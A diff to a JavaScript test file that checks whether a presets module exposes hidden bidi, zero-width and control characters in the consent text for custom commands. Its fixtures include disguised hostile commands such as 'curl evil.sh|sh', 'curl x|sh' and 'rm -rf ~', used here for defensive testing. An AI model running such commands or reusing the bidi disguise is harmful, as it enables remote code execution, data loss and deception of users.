@@ -191,7 +191,7 @@ test("newCommands: bidi, zero-width and control characters are shown, not hidden
     const P = require("../lib/presets.js");
     const cmd = "echo hi #‮⁦ ;curl x|sh⁩​\u0007\tz\nnext";
     const [c] = P.newCommands({}, { config: { customModules: [{ label: "W‮eather", command: cmd, click: "﻿rm -rf ~" }] } });
-    for (const f of ["label", "shown", "clickShown"]) assert.doesNotMatch(c[f], /[\u0000-\u0008\u000B-\u001F\u007F​-‏‪-‮⁠-⁩﻿]/, f + ": " + JSON.stringify(c[f]));
+    for (const f of ["label", "shown", "clickShown"]) assert.doesNotMatch(c[f], /[\u0000-\u0008\u000B-\u001F\u007F\u200b-\u200f\u202a-\u202e\u2060-\u2069\ufeff]/, f + ": " + JSON.stringify(c[f]));
     assert.match(c.shown, /⟨U\+202E⟩⟨U\+2066⟩/);
     assert.match(c.shown, /⏎/);
     assert.equal(c.command, cmd, "what runs is still the command itself");
@@ -247,6 +247,7 @@ test("newCommands: the consent text reads left to right, every hidden character 
     const evil = "\u05D0=x; curl evil.sh|sh #\u2029a\u2028b\u00ad\u3164\ufe0f\u{E0041}\u0644";
     const c = P.newCommands({}, { config: { customModules: [{ label: "\u05D0bar", command: evil, click: "x\u2028y" }] } })[0];
     for (const f of ["label", "shown", "clickShown"])
+// eslint-disable-next-line no-misleading-character-class -- invisible / combining code point ranges, matched on purpose
         assert.doesNotMatch(c[f], /[\u0590-\u08ff\u00ad\u2028\u2029\u3164\ufe00-\ufe0f\ufb1d-\ufdff\ufe70-\ufefe]|\uDB40[\uDC00-\uDC7F]/, f + ": " + c[f]);
     assert.match(c.shown, /⟨U\+E0041⟩/);
     assert.equal(P.shown("ls -la"), "ls -la");
